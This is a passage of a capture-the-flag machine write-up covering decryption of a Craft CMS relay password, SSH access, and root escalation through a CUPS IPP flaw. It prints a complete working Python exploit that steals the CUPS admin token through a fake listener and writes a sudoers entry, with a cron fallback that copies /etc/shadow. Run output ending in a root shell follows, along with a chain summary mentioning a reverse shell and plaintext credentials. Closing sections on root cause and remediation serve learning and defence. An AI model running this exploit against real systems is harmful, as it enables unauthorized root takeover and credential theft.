+    [value] =&gt; u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w=
+    [dateCreated] =&gt; 2026-07-16 03:19:52
+    [dateUpdated] =&gt; 2026-07-16 03:19:52
+)
+</code></pre>
+<ul>
+<li>Found a hardcoded secrets disclosure. Per OWASP standards, web applications often store API, SMTP, or third-party service configuration inside the database. We found a setting for mailRelayUser (aporter) and an encrypted mailRelayPassword.</li>
+</ul>
+<pre><code class="language-text">Result for Decryption : &lt;redacted&gt;
+</code></pre>
+<ul>
+<li>Bypassing cryptography complexity: if we tried to decrypt this manually with Python, we'd have to guess the cipher mode, extract the Initialization Vector (IV), and handle PKCS7 padding. By calling the app's native function $app-&gt;getSecurity()-&gt;decryptByKey(), we let the application do it for us. This saves time and is 100% accurate.</li>
+<li>Data-at-rest exploitation: this is a real-world simulation of a data leak. The developer did the right thing by encrypting the password in the database (defense in depth). But because we've already taken over the server and can read the .env file (where the encryption key is stored), that encryption becomes pointless. This teaches us that no matter how strong the encryption, if the key is stored in the same place as the data, the system is still vulnerable.</li>
+</ul>
+<pre><code class="language-text">aporter@portal:~$ id
+uid=1001(aporter) gid=1001(aporter) groups=1001(aporter)
+aporter@portal:~$ whoami
+aporter
+aporter@portal:~$ ls -la
+total 28
+drwxr-x--- 3 aporter aporter 4096 Sep 23 13:14 .
+drwxr-xr-x 3 root    root    4096 Sep 23 13:14 ..
+drwx------ 2 aporter aporter 4096 Sep 23 13:14 .cache
+-rw-r--r-- 1 aporter aporter  807 Mar 31  2024 .profile
+-rw-r----- 1 aporter aporter   33 Nov 28 10:35 user.txt
+aporter@portal:~$ cat user.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>We got an SSH shell as aporter and grabbed the user flag!!!</li>
+</ul>
+<p><strong>🧠 Interpretation:</strong>
+Standard enumeration that reads the .env config file leaks important data like CRAFT_SECURITY_KEY and CRAFT_DB_PASSWORD, which we can use to read the database config from the htbairways_settings table in the Craft CMS database, where there's a data leak in mailRelayPassword. Since we have the key, we can use it to decrypt and produce a password we can use to access SSH.</p>
+<h4>Step 8 — Local Enumeration &amp; Privilege Escalation</h4>
+<p><strong>🎯 Goal:</strong> Find a privesc factor after getting user access, to get root access
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">aporter@portal:~$ ps aux | grep root
+aporter@portal:~$ ss -tlnp
+aporter@portal:~$ dpkg -l | grep cups
+</code></pre>
+<ul>
+<li>The point is to look for processes connected to root, check what ports and services are running, and fingerprint the version of the service we found.</li>
+</ul>
+<pre><code class="language-python">#!/usr/bin/env python3
+import gzip
+import socket
+import struct
+import subprocess
+import sys
+import threading
+import time
+
+# Target and attacker configuration
+ATTACKER = &quot;aporter&quot;
+CAPTURE_HOST, CAPTURE_PORT = &quot;127.0.0.1&quot;, 9189
+IPP_HOST, IPP_PORT = &quot;127.0.0.1&quot;, 631
+
+# IPP (Internet Printing Protocol) Tags &amp; Operations constants
+T_OP, T_PRINTER, T_END = 0x01, 0x04, 0x03
+T_INT, T_BOOL, T_NAME, T_KEYWORD = 0x21, 0x22, 0x42, 0x44
+T_URI, T_CHARSET, T_LANG, T_MIME = 0x45, 0x47, 0x48, 0x49
+OP_PRINT_JOB, OP_RESUME_PRINTER = 0x0002, 0x0011
+OP_ADD_MODIFY_PRINTER, OP_ACCEPT_JOBS, OP_CREATE_LOCAL_PRINTER = 0x4003, 0x4008, 0x4028
+
+# --- Helper functions for crafting IPP packets ---
+def a(tag, name, val):
+    n, v = name.encode(), val.encode()
+    return bytes([tag]) + struct.pack(&quot;&gt;H&quot;, len(n)) + n + struct.pack(&quot;&gt;H&quot;, len(v)) + v
+
+def ab(name, val):
+    return a_raw(T_BOOL, name, b&quot;\x01&quot; if val else b&quot;\x00&quot;)
+
+def a_raw(tag, name, v):
+    n = name.encode()
+    return bytes([tag]) + struct.pack(&quot;&gt;H&quot;, len(n)) + n + struct.pack(&quot;&gt;H&quot;, len(v)) + v
+
+def req(op, rid, oa, pa=None, doc=b&quot;&quot;):
+    p = bytearray(struct.pack(&quot;&gt;BBHI&quot;, 2, 0, op, rid))
+    p.append(T_OP)
+    for x in oa:
+        p.extend(x)
+    if pa:
+        p.append(T_PRINTER)
+        for x in pa:
+            p.extend(x)
+    p.append(T_END)
+    p.extend(doc)
+    return bytes(p)
+
+def post(res, body, auth=None, timeout=4.0):
+    h = [f&quot;POST {res} HTTP/1.1&quot;, f&quot;Host: {IPP_HOST}:{IPP_PORT}&quot;, &quot;Content-Type: application/ipp&quot;,
+         f&quot;Content-Length: {len(body)}&quot;, &quot;Connection: close&quot;]
+    if auth:
+        h.append(f&quot;Authorization: Local {auth}&quot;)
+    r = (&quot;\r\n&quot;.join(h) + &quot;\r\n\r\n&quot;).encode(&quot;latin1&quot;) + body
+    with socket.create_connection((IPP_HOST, IPP_PORT), timeout=timeout) as s:
+        s.settimeout(timeout)
+        s.sendall(r)
+        buf = bytearray()
+        while b&quot;\r\n\r\n&quot; not in buf:
+            c = s.recv(65536)
+            if not c:
+                break
+            buf.extend(c)
+        hh, _, rest = bytes(buf).partition(b&quot;\r\n\r\n&quot;)
+        cl = 0
+        for ln in hh.split(b&quot;\r\n&quot;):
+            if ln.lower().startswith(b&quot;content-length:&quot;):
+                cl = int(ln.split(b&quot;:&quot;, 1)[1].strip())
+        pl = bytearray(rest)
+        while len(pl) &lt; cl:
+            c = s.recv(65536)
+            if not c:
+                break
+            pl.extend(c)
+        sl = hh.split(b&quot;\r\n&quot;, 1)[0].split()
+        return (int(sl[1]) if len(sl) &gt; 1 else 0), bytes(pl[:cl] if cl else pl)
+
+def st(p):
+    return struct.unpack(&quot;&gt;H&quot;, p[2:4])[0] if len(p) &gt;= 4 else -1
+
+def common():
+    return [a(T_CHARSET, &quot;attributes-charset&quot;, &quot;utf-8&quot;),
+            a(T_LANG, &quot;attributes-natural-language&quot;, &quot;en&quot;),
+            a(T_NAME, &quot;requesting-user-name&quot;, ATTACKER)]
+
+def admin(tok, op, rid, name, pa=None):
+    c, p = post(&quot;/admin/&quot;, req(op, rid, common() + [a(T_URI, &quot;printer-uri&quot;,
+               f&quot;ipp://localhost:631/printers/{name}&quot;)], pa), auth=tok)
+    return c, st(p)
+
+def print_job(name, rid, payload):
+    c, p = post(f&quot;/printers/{name}&quot;, req(OP_PRINT_JOB, rid,
+               common() + [a(T_URI, &quot;printer-uri&quot;, f&quot;ipp://localhost:631/printers/{name}&quot;),
+                           a(T_MIME, &quot;document-format&quot;, &quot;application/vnd.cups-raw&quot;),
+                           a(T_KEYWORD, &quot;compression&quot;, &quot;gzip&quot;),
+                           a(T_NAME, &quot;job-name&quot;, &quot;pwn&quot;)], doc=gzip.compress(payload)))
+    return c, st(p)
+
+# --- Fake server to steal the CUPS token ---
+class Cap(threading.Thread):
+    def __init__(self, port):
+        super().__init__(daemon=True)
+        self.port, self.token = port, None
+
+    def run(self):
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+            s.bind((CAPTURE_HOST, self.port))
+            s.listen(5)
+            s.settimeout(0.2)
+            end = time.time() + 25
+            while time.time() &lt; end and not self.token:
+                try:
+                    c, _ = s.accept()
+                except socket.timeout:
+                    continue
+                with c:
+                    d = b&quot;&quot;
+                    c.settimeout(5)
+                    while b&quot;\r\n\r\n&quot; not in d:
+                        x = c.recv(4096)
+                        if not x:
+                            break
+                        d += x
+                    tok = None
+                    for ln in d.decode(&quot;latin1&quot;, &quot;replace&quot;).splitlines():
+                        if ln.lower().startswith(&quot;authorization: local &quot;):
+                            tok = ln.split(None, 2)[2]
+                    if tok:
+                        self.token = tok
+                        # Reply with 200 OK once we've got the token
+                        ipp = (b&quot;\x02\x00\x00\x00\x00\x00\x00\x01\x01&quot;
+                               b&quot;\x47\x00\x12attributes-charset\x00\x05utf-8&quot;
+                               b&quot;\x48\x00\x1battributes-natural-language\x00\x02en\x03&quot;)
+                        c.sendall(b&quot;HTTP/1.1 200 OK\r\nContent-Type: application/ipp\r\nContent-Length: &quot;
+                                   + str(len(ipp)).encode() + b&quot;\r\nConnection: close\r\n\r\n&quot; + ipp)
+                    else:
+                        # Bait CUPS into sending the token with an HTTP 401
+                        c.sendall(b&quot;HTTP/1.1 401 Unauthorized\r\nWWW-Authenticate: Local trc=\&quot;y\&quot;\r\n&quot;
+                                  b&quot;Content-Length: 0\r\nConnection: close\r\n\r\n&quot;)
+
+# --- Arbitrary File Write function ---
+def drop(tok, tag, path, payload, tries=12):
+    for i in range(tries):
+        name = f&quot;{tag}{i}{time.time_ns() % 100000}&quot;
+        c, s = admin(tok, OP_ADD_MODIFY_PRINTER, 100 + i, name, [
+            a(T_URI, &quot;device-uri&quot;, f&quot;file://{path}&quot;),
+            a(T_NAME, &quot;printer-name&quot;, name),
+            a(T_NAME, &quot;ppd-name&quot;, &quot;raw&quot;),
+            ab(&quot;printer-is-temporary&quot;, False),
+            ab(&quot;printer-is-accepting-jobs&quot;, True),
+            a_raw(T_INT, &quot;printer-state&quot;, struct.pack(&quot;&gt;i&quot;, 3)),
+        ])
+        admin(tok, OP_ACCEPT_JOBS, 300 + i, name)
+        admin(tok, OP_RESUME_PRINTER, 400 + i, name)
+        pc, ps = print_job(name, 500 + i, payload)
+        print(f&quot;    [{tag}] queue add 0x{s:04x} / print HTTP {pc} 0x{ps:04x}&quot;, flush=True)
+        time.sleep(1.0)
+
+def is_root():
+    r = subprocess.run([&quot;sudo&quot;, &quot;-n&quot;, &quot;/bin/sh&quot;, &quot;-c&quot;, &quot;id&quot;], capture_output=True, text=True)
+    return r.returncode == 0, (r.stdout + r.stderr).strip()
+
+# --- Main Execution ---
+def main():
+    # 1. Run the listener to steal the token
+    cap = Cap(CAPTURE_PORT)
+    cap.start()
+    time.sleep(0.4)
+    
+    # 2. Trigger CUPS to contact our fake listener
+    body = req(OP_CREATE_LOCAL_PRINTER, 3,
+               common() + [a(T_URI, &quot;printer-uri&quot;, &quot;ipp://localhost:631/&quot;)],
+               [a(T_NAME, &quot;printer-name&quot;, &quot;tokenleak&quot;),
+                a(T_URI, &quot;device-uri&quot;, f&quot;ipp://{CAPTURE_HOST}:{CAPTURE_PORT}/ipp/print&quot;)])
+    raw = (f&quot;POST / HTTP/1.1\r\nHost: {IPP_HOST}:{IPP_PORT}\r\nContent-Type: application/ipp\r\n&quot;
+           f&quot;Content-Length: {len(body)}\r\nConnection: close\r\n\r\n&quot;).encode(&quot;latin1&quot;) + body
+    s = socket.create_connection((IPP_HOST, IPP_PORT), timeout=4)
+    s.sendall(raw)
+    s.settimeout(2)
+    try:
+        s.recv(4096)
+    except Exception:
+        pass
+    s.close()
+    
+    cap.join(timeout=20)
+    if not cap.token:
+        print(&quot;[-] no token&quot;); return 1
+    tok = cap.token
+    print(&quot;[+] Local token:&quot;, tok, flush=True)
+
+    # 3. Use the token to write into /etc/sudoers.d/
+    print(&quot;[*] step 1: write sudoers fragment&quot;, flush=True)
+    drop(tok, &quot;sw&quot;, &quot;/etc/sudoers.d/aporter-pwn&quot;,
+         f&quot;{ATTACKER} ALL=(ALL) NOPASSWD: ALL\n&quot;.encode())
+    ok, out = is_root()
+    print(f&quot;[*] sudo -n id -&gt; rc_ok={ok} :: {out}&quot;, flush=True)
+    if ok:
+        print(&quot;[+] ROOT via sudoers&quot;, flush=True)
+        return 0
+
+    # 4. Fallback: if sudoers fails, write to a cronjob
+    print(&quot;[*] step 2: fallback /etc/cron.d&quot;, flush=True)
+    drop(tok, &quot;cw&quot;, &quot;/etc/cron.d/aporter-pwn&quot;,
+         f&quot;* * * * * root cp /etc/shadow /tmp/shadow-{ATTACKER} 2&gt;/dev/null; chmod 644 /tmp/shadow-{ATTACKER}\n&quot;.encode())
+    print(&quot;[*] waiting up to 90s for cron...&quot;, flush=True)
+    for _ in range(90):
+        ok, out = is_root()
+        if ok:
+            print(&quot;[+] ROOT via cron&quot;, flush=True)
+            return 0
+        if subprocess.run([&quot;test&quot;, &quot;-f&quot;, f&quot;/tmp/shadow-{ATTACKER}&quot;]).returncode == 0:
+            print(&quot;[+] cron payload executed (root-owned /tmp/shadow-%s)&quot; % ATTACKER, flush=True)
+            return 0
+        time.sleep(1)
+    print(&quot;[-] no root yet&quot;, flush=True)
+    return 1
+
+if __name__ == &quot;__main__&quot;:
+    sys.exit(main())
+</code></pre>
+<ul>
+<li>
+<p>What's actually happening in this exploit, in simple terms:
+SIMPLE ANALOGY: &quot;The Naive Warehouse Manager&quot;
+Imagine the CUPS service (running as ROOT / the system's &quot;god mode&quot;) as a Warehouse Manager who's very powerful but a bit &quot;naive&quot; and obedient to protocol.</p>
+<p>Rule 1: Anyone (even a regular staffer like aporter) can register a &quot;New Device&quot; (Printer) into the warehouse.
+Rule 2: If that New Device asks for a &quot;VIP Access Card&quot; (Admin Token) for syncing, the Warehouse Manager will hand it over because he thinks it's standard procedure.
+Rule 3: Whoever holds the &quot;VIP Access Card&quot; can tell the Warehouse Manager to place a &quot;Document&quot; (File) in any room, including the Secret Vault (/etc/sudoers.d/).</p>
+</li>
+</ul>
+<p>This exploit.py script is basically an automation of that trick (system-level social engineering).</p>
+<ul>
+<li>
+<p>What the script runs covers 3 acts of the CUPS exploit:
+🎭 ACT 1: Setting the Trap</p>
+<p>Function in the script: class Cap(threading.Thread)
+What happens? The script opens a &quot;fake shop&quot; (server listener) at local address 127.0.0.1 port 9189. This shop pretends to be a printer.
+The trick: when CUPS reaches out to this fake shop to say hi to the new printer, the fake shop replies with an error message: &quot;HTTP 401 Unauthorized. I'm locked, please show your VIP Access Card (Token)!&quot; (Header: WWW-Authenticate: Local trc=&quot;y&quot;).</p>
+</li>
+</ul>
+<p>🎭 ACT 2: Stealing the Vault Key (The Token Leak)</p>
+<p>Function in the script: the beginning of def main()
+What happens? The script tells CUPS: &quot;Hey CUPS, please add a new printer, its address is at my fake shop (port 9189) okay?&quot;.
+Result: Naive CUPS will contact port 9189. Our fake shop refuses and asks for the Token. CUPS, thinking this is a normal printer-to-printer sync procedure, leaks its secret Admin Token across the network. Our fake shop captures that token (self.token = tok).
+Current status: we (user aporter) now hold CUPS's VIP Access Card (Admin Token).</p>
+<p>🎭 ACT 3: Writing the Magic Letter (Arbitrary File Write)</p>
+<p>Function in the script: def drop(tok, tag, path, payload, tries=12)
+What happens? Now that we have the Admin Token, we can tell CUPS (running as ROOT) to do pretty much anything.
+The trick: we tell CUPS to create another printer, but this time its address (device-uri) isn't a physical machine, it's a system file: file:///etc/sudoers.d/aporter-pwn.
+Payload (the &quot;print job&quot;): we send a &quot;print job.&quot; But instead of printing ink onto paper, we tell CUPS to &quot;print&quot; (write) this magic text into that file:
+aporter ALL=(ALL) NOPASSWD: ALL
+Result: because CUPS is ROOT, the file /etc/sudoers.d/aporter-pwn gets created with root privileges. The user aporter is now officially recognized by the system as a user who can become ROOT without a password.</p>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text">root           1  0.0  0.3  21968 13132 ?        Ss   10:34   0:03 /sbin/init
+root          53  0.0  0.4  50356 17072 ?        Ss   10:34   0:01 /usr/lib/systemd/systemd-journald
+root         112  0.0  0.1  24396  6552 ?        Ss   10:34   0:00 /usr/lib/systemd/systemd-udevd
+root         280  0.0  0.0   7224  2688 ?        Ss   10:35   0:00 /usr/sbin/cron -f -P
+root         281  0.0  0.1  19152  6692 ?        Ss   10:35   0:00 /usr/sbin/cupsd -f
+root         289  0.0  0.9 242756 37960 ?        Ss   10:35   0:02 php-fpm: master process (/etc/php/8.3/fpm/php-fpm.conf)
+root         314  0.0  0.2  18020  8636 ?        Ss   10:35   0:00 /usr/lib/systemd/systemd-logind
+root         340  0.0  0.3 468600 13248 ?        Ssl  10:35   0:00 /usr/libexec/udisks2/udisksd
+root         348  0.0  0.2  12024  8212 ?        Ss   10:35   0:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups
+root         355  0.0  0.0  11160  2108 ?        Ss   10:35   0:00 nginx: master process /usr/sbin/nginx -g daemon on; master_process on;
+root         374  0.0  0.0   6148  2112 pts/0    Ss+  10:35   0:00 /sbin/agetty -o -p -- \u --noclear --keep-baud - 115200,38400,9600 linux
+root        1439  0.0  0.2  14968 10668 ?        Ss   14:01   0:00 sshd: aporter [priv]
+aporter     1677  0.0  0.0   7076  2116 pts/2    S+   14:20   0:00 grep --color=auto root
+
+State    Recv-Q   Send-Q     Local Address:Port     Peer Address:Port  Process  
+LISTEN   0        4096             0.0.0.0:22            0.0.0.0:*              
+LISTEN   0        511              0.0.0.0:80            0.0.0.0:*              
+LISTEN   0        4096           127.0.0.1:631           0.0.0.0:*              
+LISTEN   0        80             127.0.0.1:3306          0.0.0.0:*              
+LISTEN   0        4096       127.0.0.53%lo:53            0.0.0.0:*              
+LISTEN   0        4096          127.0.0.54:53            0.0.0.0:*              
+LISTEN   0        4096                [::]:22               [::]:*              
+LISTEN   0        511                 [::]:80               [::]:*              
+LISTEN   0        4096               [::1]:631              [::]:*
+
+ii  libcups2t64:amd64                 2.4.7-1.2ubuntu7.14                              amd64        Common UNIX Printing System(tm) - Core library
+</code></pre>
+<ul>
+<li>Here we found the privesc factor through a service called CUPS, version 2.4.7</li>
+<li>This version is highly vulnerable to a CUPS Admin Token Leak and Arbitrary File Write.</li>
+</ul>
+<p>Run exploit.py and get access as Root, then grab the root flag</p>
+<pre><code class="language-bash">aporter@portal:/tmp$ wc -l exploit.py
+219 exploit.py
+aporter@portal:/tmp$ python3 exploit.py
+[+] Local token: AA4E48ED15C7ACC6FA8DF2C217C31356
+[*] step 1: write sudoers fragment
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+    [sw] queue add 0x0000 / print HTTP 200 0x0000
+[*] sudo -n id -&gt; rc_ok=True :: uid=0(root) gid=0(root) groups=0(root)
+[+] ROOT via sudoers
+aporter@portal:/tmp$ sudo -n /bin/bash -p
+root@portal:/tmp# whoami
+root
+root@portal:/tmp# cat /root/root.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>PWNED!!!</li>
+</ul>
+<p><strong>🧠 Interpretation:</strong>
+In pentesting it's crucial to look for processes running as root and find the relationships between users. In this phase we proved the CUPS service is affected by a Logic Flaw in the IPP (Internet Printing Protocol) that turns the &quot;print a document&quot; feature into an Arbitrary File Write weapon with ROOT privileges.</p>
+<h3>Exploit / Solver Script (full chain summary)</h3>
+<pre><code class="language-text">Short chain from start to finish (see the full script per step above):
+1. RDP contractor:Contractor2026! -&gt; sudo su -&gt; enable wlan2/wlan3
+2. Sniff wlan3 (monitor mode) -&gt; capture jenny:Fl1ghtDeck2026!
+3. Login /admin Craft CMS -&gt; rce.py (Yii Gadget Chain) -&gt; reverse shell www-data
+4. cat .env -&gt; grab CRAFT_SECURITY_KEY -&gt; decryptByKey() -&gt; Skyp0rt_Relay!26
+5. ssh aporter@target -&gt; user.txt
+6. exploit.py (CUPS IPP token leak) -&gt; write /etc/sudoers.d/aporter-pwn -&gt; sudo -n /bin/bash -p -&gt; root.txt
+</code></pre>
+<h2>5. Failed Attempts &amp; Lessons Learned</h2>
+<table>
+<thead>
+<tr>
+<th>Attempt</th>
+<th>Why it failed</th>
+<th>Lesson</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Logging in with <code>admin:admin</code> on the <code>/miles</code> panel</td>
+<td>Login succeeded but gave no escalation path whatsoever — pure dead end</td>
+<td>Common credentials are still worth a quick try early on, but don't force it if it doesn't open a new path</td>
+</tr>
+<tr>
+<td>Cracking the bcrypt hash for <code>admin</code> extracted via Blind SQLi</td>
+<td>High bcrypt cost factor, wasted a lot of time with no result — rabbit hole</td>
+<td>Once you find a faster RCE path (Yii Gadget Chain), there's no need to force the slower cracking route; validate a value is realistic before going all-in</td>
+</tr>
+<tr>
+<td>Manually decrypting <code>mailRelayPassword</code> in Python (guessing cipher mode/IV/padding)</td>
+<td>Prone to guessing the wrong AES mode, IV, and PKCS7 padding</td>
+<td>If the target application has a native decryption function (<code>$app-&gt;getSecurity()-&gt;decryptByKey()</code>), use it — faster and 100% accurate compared to reinventing cryptography yourself</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Root Cause</h2>
+<p>There are three layers of failure stacked on top of each other in this box:</p>
+<ol>
+<li><strong>Unencrypted open Wi-Fi</strong> on the &quot;HTB International WiFi&quot; network means all HTTP traffic — including the <code>/miles/login.php</code> login form — can be sniffed by anyone within signal range.</li>
+<li><strong>A vulnerable version of Craft CMS</strong>, affected by two flaws at once: Blind SQL Injection on <code>ElementSearchController</code> (CVE-2026-31858, not yet patched to 5.9.9) and Remote Code Execution via a Yii Gadget Chain on <code>AttributeTypecastBehavior</code> (similar to CVE-2026-25498 / GHSA-qrgm-p9w5-rrfw), which lets an authenticated user smuggle in a malicious object configuration.</li>
+<li><strong>Secrets stored right next to their own key</strong> — <code>CRAFT_SECURITY_KEY</code> sitting in <code>.env</code>, readable the moment RCE is achieved, making the encrypted database password pointless — and a <strong>vulnerable CUPS version (CVE-2026-34990)</strong> that can be tricked into leaking its local admin token to a third-party listener, which is then used to write an arbitrary file as root.</li>
+</ol>
+<p><strong>Real-world equivalent:</strong> This pattern closely mirrors real incidents in OT/industrial environments (airports included), where a rushed-out &quot;guest&quot;/operational Wi-Fi network with no encryption becomes the initial entry point, followed by a chain of internal CMS/application vulnerabilities (as repeatedly reported in Craft CMS advisories and GHSAs throughout 2026) and a system-service vulnerability like CUPS (CVE-2026-34990, published April 2026) as the follow-up escalation path — showing that one small oversight at the edge (a wireless network) can snowball into full root takeover.</p>
+<h2>7. How to Prevent It (Defense Perspective)</h2>
+<h3>Remediation Recommendations</h3>
+<table>
+<thead>
+<tr>
+<th>Priority</th>
+<th>Fix</th>
+<th>Type</th>
+<th>Effort</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>🔴 Immediate</td>
+<td>Enable WPA2/WPA3 on all operational SSIDs, including &quot;HTB International WiFi&quot;; enforce end-to-end HTTPS for login forms (<code>/miles/login.php</code>)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🔴 Immediate</td>
+<td>Update Craft CMS to the latest version (≥ 5.9.9 for the SQLi, and the patched version for the Yii Gadget Chain RCE)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🔴 Immediate</td>
+<td>Update the <code>cups</code>/<code>cups-daemon</code> package to a version that fixes CVE-2026-34990 (local admin token coercion &amp; arbitrary file write)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🟠 Short-term</td>
+<td>Don't store <code>CRAFT_SECURITY_KEY</code> on the same server as the encrypted data — move it to a separate secret manager (Vault/KMS)</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>🟠 Short-term</td>
+<td>Restrict access to the CUPS admin interface (<code>/admin/</code>) to localhost only when genuinely needed, and disable <code>cups-browsed</code>/auto-discovery if unused</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>🟡 Long-term</td>
+<td>Implement network segmentation: the contractor workstation shouldn't have a direct path to any additional operational network without approval &amp; monitoring</td>
+<td>Architecture</td>
+<td>High</td>
+</tr>
+<tr>
+<td>🟡 Long-term</td>
+<td>WAF rule to detect the <code>as &lt;behavior&gt;</code> / <code>on *</code> keys in JSON payloads sent to Craft CMS admin endpoints</td>
+<td>Process</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Secure code example (secret storage mitigation):</strong></p>
+<pre><code class="language-bash"># Before (vulnerable) — the encryption key &amp; encrypted data live on the same server
+CRAFT_SECURITY_KEY=IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr   # in .env, readable if RCE is achieved
+
+# After (safer) — the key is pulled from an external secret manager at runtime
+CRAFT_SECURITY_KEY=$(vault kv get -field=craft_security_key secret/craft-cms)
+</code></pre>
+<h2>8. Key Takeaways</h2>
+<ul>
+<li>✅ Open Wi-Fi + plaintext HTTP = a deadly combo for credential sniffing, even if you only grab 1 packet</li>
+<li>✅ Don't give up too fast on one path (Blind SQLi) if it turns out to be a rabbit hole — always check for other nearby flaws (Yii Gadget Chain RCE)</li>
+<li>✅ If the target app has a native decrypt function, use it instead of reverse-engineering the cryptography yourself</li>
+<li>✅ <code>.env</code> is a treasure chest — always check it as soon as you land RCE, especially for a <code>SECURITY_KEY</code></li>
+<li>✅ A &quot;naive&quot; CUPS can be tricked into leaking an admin token via a fake listener — a classic logic flaw in the IPP protocol</li>
+<li>✅ Full attack chain: Open Wi-Fi Sniffing → Craft CMS RCE → Secrets Leak → CUPS Privesc → Root</li>
+</ul>
+<h2>9. Short Timeline</h2>
+<table>
+<thead>
+<tr>
+<th>Time (relative)</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>00:00</td>
+<td>Started nmap scan, found ports 22 &amp; 3389</td>
+</tr>
+<tr>
+<td>00:05</td>
+<td>Logged into RDP with <code>contractor</code>, checked <code>ip a</code>, found wlan2/wlan3 down</td>
+</tr>
+<tr>
+<td>00:10</td>
+<td>Enabled wlan2, scanned, found SSID &quot;HTB International WiFi&quot; (open)</td>
+</tr>
+<tr>
+<td>00:15</td>
+<td>Tried logging into <code>/miles</code> with <code>admin:admin</code> — dead end</td>
+</tr>
+<tr>
+<td>00:20</td>
+<td>Monitor mode on wlan3, sniffed for 120 seconds, got <code>jenny:Fl1ghtDeck2026!</code></td>
+</tr>
+<tr>
+<td>00:30</td>
+<td>Logged into Craft CMS <code>/admin</code>, fingerprinted version 5.9.8, tried Blind SQLi (CVE-2026-31858)</td>
+</tr>
+<tr>
+<td>00:50</td>
+<td>Blind SQLi succeeded in extracting the admin hash, but cracking it became a rabbit hole</td>
+</tr>
+<tr>
+<td>01:00</td>
+<td>Ran <code>rce.py</code> (Yii Gadget Chain) → <code>www-data</code> reverse shell</td>
+</tr>
+<tr>
+<td>01:10</td>
+<td>Read <code>.env</code>, decrypted <code>mailRelayPassword</code> → <code>Skyp0rt_Relay!26</code></td>
+</tr>
+<tr>
+<td>03:51 (≈14:01)</td>
+<td>SSH'd in as <code>aporter</code>, grabbed <code>user.txt</code></td>
+</tr>
+<tr>
+<td>04:10 (≈14:20)</td>
+<td>Local enumeration, found vulnerable CUPS 2.4.7</td>
+</tr>
+<tr>
+<td>04:20</td>
+<td>Ran <code>exploit.py</code> (CUPS IPP token leak), <code>sudo -n /bin/bash -p</code> → <code>root.txt</code> 🏁</td>
+</tr>
+</tbody>
+</table>
+<h2>References</h2>
+<ol>
+<li>GitHub Security Advisory. <em>Craft CMS vulnerable to Blind SQL Injection via <code>ElementSearchController</code></em>. CVE-2026-31858. 2026. https://nvd.nist.gov/vuln/detail/CVE-2026-31858 — accessed 2026-11-28</li>
+<li>GitHub Security Advisory. <em>Craft CMS vulnerable to potential authenticated RCE via malicious attached Behavior (<code>AttributeTypecastBehavior</code>)</em>. GHSA-qrgm-p9w5-rrfw / CVE-2026-25498. 2026. https://osv.dev/vulnerability/GHSA-qrgm-p9w5-rrfw — accessed 2026-11-28</li>
+<li>OpenPrinting / NVD. <em>CUPS: Local print admin token disclosure &amp; arbitrary root file write via temporary printers</em>. CVE-2026-34990. 2026. https://nvd.nist.gov/vuln/detail/cve-2026-34990 — accessed 2026-11-28</li>
+<li>OWASP. <em>OWASP Top 10 — Cryptographic Failures &amp; Security Misconfiguration</em>. https://owasp.org/Top10/ — accessed 2026-11-28</li>
+<li>Related CWE / techniques: CWE-89 (SQL Injection), CWE-470 (Unsafe Reflection / Gadget Chain), CWE-287 (Improper Authentication), CWE-319 (Cleartext Transmission of Sensitive Information)</li>
+</ol>
 
 </article>
 
